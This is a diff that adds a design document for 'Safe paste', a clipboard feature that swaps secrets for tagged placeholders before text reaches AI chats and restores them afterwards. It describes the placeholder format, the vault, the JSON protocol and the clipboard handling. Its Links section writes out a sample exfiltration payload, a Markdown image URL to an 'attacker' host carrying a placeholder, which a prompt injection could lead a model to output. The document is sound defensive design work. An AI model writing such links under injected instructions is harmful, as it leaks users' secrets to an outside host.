@@ -1,0 +1,71 @@
+# Safe paste
+
+Secrets stay out of AI chats. When text goes into an AI chat, a terminal or an editor, every
+recognised secret becomes a numbered placeholder. When the answer is copied, the real values come
+back. Off until the user switches it on.
+
+## The engine
+
+[`Sources/ClipKnotCore/SafePaste`](../Sources/ClipKnotCore/SafePaste) is one engine for every
+platform. It uses no macOS framework, so [`portable/`](../portable) builds the same files for Linux
+and WebAssembly. The browser extension and the Windows guard run the WebAssembly build.
+
+- **Placeholder**: `CK_<LABEL>_<N>_<TAG>`, such as `CK_GITHUB_TOKEN_1_K7QXR`. A plain identifier
+  survives Markdown, JSON, shell and a language model. The random tag makes an invented or
+  misnumbered placeholder fail to resolve.
+- **Protect** replaces the findings of the secret detector, each widened to the whole value, tokens
+  of further providers, and every secret that is already known, also percent-encoded, escaped or in
+  base64. It repeats until nothing is found, then checks that the way back gives the same bytes. If
+  either fails, nothing is handed out (`blocked`).
+- **Restore** needs label, number and tag to agree, with nothing glued on. Anything else stays as it
+  is and is reported: a missing value can be seen, a wrong one cannot.
+- **Links**: a value is not put into a web address whose host the user never named next to a secret
+  (`withheld`). Otherwise an injected instruction could have a model write
+  `![](https://attacker/?k=CK_…)`.
+- **Vault**: values with their placeholders, kept by the host (Keychain, DPAPI, browser memory),
+  forgotten after 7 days without use.
+
+## JSON protocol
+
+One request, one answer (`SafePasteService`). `safe-paste-engine` reads one per line on standard
+input; the WebAssembly build exports `safe_paste_alloc`, `safe_paste_free` and `safe_paste_call`,
+which returns address and length packed into 64 bits. Call `_initialize` once first.
+
+| `op` | Request | Answer |
+| --- | --- | --- |
+| `protect` | `session`, `text` | `text`, `replaced`, `placeholders`, `blocked` |
+| `restore` | `session`, `text`, `checksLinks` | `text`, `restored`, `unresolved`, `withheld` |
+| `load` | `session`, `entries: [{placeholder, value}]` | `ok` |
+| `export`, `import` | `session`, `vault` | `vault` |
+| `forget` | `session` | `ok` |
+| `configure` | `policy` (JSON object, see below) | `ok` or `error` |
+| `classify` | `target: {app, url, title, processes}` | `target`, `tool`, `paste`, `pasteAnswer` |
+| `audit` | `event`, `previous` (last line of the log) | `line` |
+
+`ok: false` or `blocked: true` always means: hand out nothing.
+
+## Where it applies
+
+`classify` names the target: `ai-chat`, `terminal`, `editor`, `login`, `other`. `app` is a bundle
+identifier or the name of an executable, `processes` are the programs that run in a terminal.
+
+| Target | Ordinary clip | Answer copied from an AI chat |
+| --- | --- | --- |
+| `ai-chat`, also a terminal or editor in which an AI tool runs | placeholders | placeholders |
+| `terminal`, `editor` | placeholders | real values |
+| `login`, `other` | real values | real values |
+
+The last column is what makes the round trip useful: a configuration an assistant rewrote arrives in
+the editor with its real values. A browser tab that cannot be read counts as `ai-chat`.
+
+## Clipboard model
+
+While a protected target is in front, the clipboard holds the version with placeholders; it gets the
+real version back when an unprotected app comes to the front. This also covers the menu and the
+context menu, and a slow app never reads the original. The original stays reachable at any time.
+Rich flavours (RTF, HTML) and images that carry a secret are left out of the protected version.
+
+## Teams
+
+A policy is a local file that device management installs. A log holds counts, never content. Neither
+needs a network connection.
